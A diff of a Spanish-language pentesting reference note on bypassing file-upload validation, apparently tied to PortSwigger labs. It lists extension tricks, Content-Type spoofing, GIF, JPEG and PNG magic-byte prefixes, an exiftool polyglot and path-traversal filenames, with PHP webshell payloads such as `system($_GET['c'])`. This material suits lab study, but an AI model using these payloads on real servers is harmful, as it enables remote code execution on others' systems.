@@ -10,8 +10,7 @@ tags:
 
 # File upload bypass - matriz de referencia
 
-> [!info] Referencia pura, no un zettel
-> Cada capa de validación tiene su bypass; se prueban en orden hasta que uno pasa. Criterio en [[File upload - bypass de validación]]; decisión y árbol en [[MOC - File upload]]. La webshell que subís, en [[Webshells - matriz de referencia]]. Labs resueltos de cada capa en [[@portswigger-file-upload-labs]].
+Cada capa de validación tiene su bypass; se prueban en orden hasta que uno pasa. La webshell que subís, en [[Webshells - matriz de referencia]]. Labs resueltos de cada capa en [[@portswigger-file-upload-labs]].
 
 ## Por dónde empezar
 Antes del formulario: si `OPTIONS` lista `PUT` en `Allow:`, se escribe el archivo directo sin pasar por ninguna validación → [[Métodos HTTP escribibles - matriz de referencia]]. Si hay formulario, atacar las capas en orden, de la más débil a la más dura: **extensión (negra → blanca) → `Content-Type` → magic bytes → polyglot**. En paralelo, si el nombre no se sanitiza, **path traversal** elige dónde cae. Si el archivo sube pero no ejecuta, el combo es [[LFI - inclusión local]]. Si sube y ejecuta pero un escaneo lo borra después, no es un bypass: es una race de recurso transitorio → [[Race - subestado oculto]] (ruta por [[MOC - Race conditions]]).
@@ -30,7 +29,6 @@ Antes del formulario: si `OPTIONS` lista `PUT` en `Allow:`, se escribe el archiv
 | `shell.php.jpg` `shell.jpg.php` | Doble extensión: gana la última si ejecuta por ella, o Apache mal configurado ejecuta cualquier `.php` en el nombre |
 | `shell.php:.jpg` `shell.php;.jpg` | Separadores que algunos parsers (IIS/NTFS ADS) cortan antes de guardar |
 
-
 ## Extensión — lista blanca
 `.jpg` obligatorio. Vías:
 
@@ -40,14 +38,12 @@ Antes del formulario: si `OPTIONS` lista `PUT` en `Allow:`, se escribe el archiv
 | `web.config` con handler de `.jpg` | Equivalente en IIS |
 | `shell.jpg` + [[LFI - inclusión local]] | Si no ejecuta solo, se incluye vía LFI (el combo) |
 
-
 ## Content-Type / MIME
 
 | Payload | Por qué pasa |
 |---|---|
 | `Content-Type: image/png` en la parte multipart | Cambiar el header en la request (Burp) aunque el archivo sea PHP. Vence la validación que solo mira el `Content-Type` declarado |
 | `Content-Type: image/jpeg` | Ídem; probar varios tipos de imagen según lo que acepte |
-
 
 ## Magic bytes / firma
 Cuando validan los primeros bytes del contenido:
@@ -57,7 +53,6 @@ Cuando validan los primeros bytes del contenido:
 | `GIF89a;<?php system($_GET['c']); ?>` | Prepender la firma GIF: los magic bytes dicen "imagen", el resto es PHP ejecutable |
 | `\xFF\xD8\xFF` + PHP | Firma JPEG por delante del payload |
 | `\x89PNG\r\n\x1a\n` + PHP | Firma PNG por delante |
-
 
 ## Polyglot — imagen válida + código
 Un archivo que **es** una imagen válida Y contiene PHP: pasa la validación de contenido (se abre como imagen) y ejecuta si se incluye/procesa como PHP. Se arma con `exiftool` metiendo el payload en un campo de comentario:
@@ -71,7 +66,6 @@ exiftool -Comment='<?php system($_GET[c]); ?>' foto.jpg -o shell.php
 | `../../../var/www/html/shell.php` | Si el nombre no se sanitiza, elige **dónde** cae: sacarlo de un directorio no ejecutable al webroot |
 | `..%2f..%2f..%2fshell.php` | Ídem con la barra URL-encodeada cuando el filtro depura `../` literal |
 | `../existing.php` | Sobrescribir un archivo existente |
-
 
 ## Ejemplo — cadena de prueba típica
 
